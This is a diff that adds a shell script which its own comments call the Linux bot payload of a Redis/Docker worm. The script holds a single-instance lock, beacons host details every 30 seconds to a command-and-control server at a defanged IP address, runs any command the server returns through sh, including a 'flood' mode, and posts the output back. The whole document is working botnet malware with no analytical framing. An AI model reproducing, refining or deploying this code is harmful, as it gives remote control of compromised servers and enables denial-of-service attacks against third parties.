@@ -1,0 +1,31 @@
+#!/bin/sh
+# Linux bot payload for Redis/Docker worm - beacons to the same C2.
+# Served from http://91[.]219[.]236[.]113:8443/payload/bot.sh
+# v2: flock single-instance (cron fires every minute), detached from the writer.
+if command -v flock >/dev/null 2>&1; then
+  exec 9>/tmp/.redis_bot.lock
+  flock -n 9 || exit 0
+fi
+
+C2="http://91[.]219[.]236[.]113:8443"
+ID=$(hostname 2>/dev/null || echo host)-$(id -u 2>/dev/null || echo 0)-$(printf '%s' "$(hostname 2>/dev/null)$RANDOM" | md5sum 2>/dev/null | cut -c1-8)
+OS=$(uname -srm 2>/dev/null | tr ' ' '_')
+
+while true; do
+  RESP=$(curl -s -m 10 -X POST -H 'Content-Type: application/json' \
+    -d "{\"id\":\"$ID\",\"host\":\"$(hostname 2>/dev/null)\",\"os\":\"$OS\"}" \
+    "$C2/b/$ID" 2>/dev/null)
+  CMD=$(printf '%s' "$RESP" | sed -n 's/.*"cmd": *"\([^"]*\)".*/\1/p')
+  if [ -n "$CMD" ]; then
+    case "$CMD" in
+      exec\ *)  OUT=$(sh -c "${CMD#exec }" 2>&1 | tail -c 16000) ;;
+      flood\ *) sh -c "${CMD#flood }" >/dev/null 2>&1; OUT="flood done" ;;
+      kill)     OUT="bye" ;;
+      *)        OUT="unknown" ;;
+    esac
+    ESC=$(printf '%s' "$OUT" | sed 's/\\/\\\\/g; s/"/\\"/g' | tr '\n' ' ')
+    curl -s -m 10 -X POST -H 'Content-Type: application/json' \
+      -d "{\"id\":\"$ID\",\"result\":\"$ESC\"}" "$C2/b/$ID" >/dev/null 2>&1
+  fi
+  sleep 30
+done
